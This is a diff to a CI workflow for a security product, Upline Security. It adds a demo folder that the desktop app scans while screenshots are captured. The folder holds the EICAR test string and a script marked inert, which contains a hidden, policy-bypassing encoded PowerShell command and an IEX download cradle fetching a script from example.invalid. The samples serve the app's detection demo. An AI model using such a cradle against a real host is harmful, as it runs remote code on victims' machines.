@@ -67,12 +67,22 @@ jobs:
         shell: pwsh
         run: |
           $out = Join-Path $PWD 'artifacts/screenshots'
-          $p = Start-Process -FilePath ./artifacts/Desktop/Upline.Security.Desktop.exe -ArgumentList @('--capture-screenshots', $out, '--lang', 'fr') -PassThru
+          # Dossier de démonstration : fichier de test EICAR (standard inoffensif, reconstitué ici,
+          # jamais stocké dans le dépôt), script suspect inerte et fichier sain.
+          $demo = Join-Path $env:RUNNER_TEMP 'upline-demo'
+          New-Item -ItemType Directory -Force $demo | Out-Null
+          $eicar = 'X5O!P%@AP[4\PZX54(P^)7CC)7}$' + 'EICAR-STANDARD-' + 'ANTIVIRUS-TEST-FILE!$H+H*'
+          [IO.File]::WriteAllText((Join-Path $demo 'eicar-test.com'), $eicar, [Text.Encoding]::ASCII)
+          $cradle = "# Echantillon de test UPLINE (inerte)`npowershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand VABlAHMAdAAgAFUAUABMAEkATgBFACAAaQBuAGUAcgB0AGUAIAB1AG4AaQBxAHUAZQBtAGUAbgB0ACAAcABvAHUAcgAgAGwAZQBzACAAdABlAHMAdABzAA==`nIEX (New-Object Net.WebClient).DownloadString('http://example.invalid/a.ps1')`n"
+          [IO.File]::WriteAllText((Join-Path $demo 'chargeur.ps1'), $cradle)
+          'UPLINE SECURITY - fichier sain.' | Set-Content (Join-Path $demo 'lisez-moi.txt')
+          Get-ChildItem $demo | Format-Table Name, Length
+          $p = Start-Process -FilePath ./artifacts/Desktop/Upline.Security.Desktop.exe -ArgumentList @('--capture-screenshots', $out, '--lang', 'fr', '--demo-scan', $demo) -PassThru
           if (-not $p.WaitForExit(240000)) { $p.Kill(); throw 'Capture timeout' }
           Get-Content (Join-Path $out 'capture.log')
           $count = (Get-ChildItem $out -Filter *.png).Count
           "$count screenshots"
-          if ($count -lt 12) { throw 'Missing screenshots' }
+          if ($count -lt 18) { throw 'Missing screenshots' }
 
       - name: Restart service (stop / start)
         shell: pwsh
